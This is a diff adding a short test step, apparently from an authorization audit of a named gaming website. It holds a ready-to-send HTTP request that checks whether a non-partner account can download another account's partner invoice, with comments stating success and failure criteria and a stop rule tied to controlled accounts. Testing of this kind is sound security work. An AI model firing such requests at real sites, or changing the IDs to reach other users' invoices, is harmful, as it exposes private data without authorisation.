@@ -1,0 +1,14 @@
+# RUNG 1 / CONFIRM — single variable changed: requester B -> A (non-partner). Same object 32900 (B's own, controlled).
+# Identity: A = gamer-e92adsdef4, uid 33296479 (NON-partner, customerStatus=Visitor)
+# Fire as in-page fetch in Chrome profile logged in as A (credentials:'include').
+GET /en/partnership/?process=downloadPartnerInvoice&paymentId=32900&v=1797400000001 HTTP/2
+Host: www.instant-gaming.com
+Cookie: {{A_COOKIE}}
+Accept: application/pdf,*/*
+Referer: https://www.instant-gaming.com/en/partnership/
+
+# ORACLE: 200 + content-type application/pdf + length == baseline => non-partner A read partner B's invoice
+#         = missing role gate AND missing object-ownership check (BFLA/BOLA). Clean controlled-account proof.
+# REFUTE: 403 / 302->enrollment / 200 text/html enrollment / 404 => gate present -> see on_block.
+# STOP: leaked doc is B's own (operator-owned); save headers + first bytes to evidence/. Do not climb past here
+#       if controlled-account impact is sufficient.
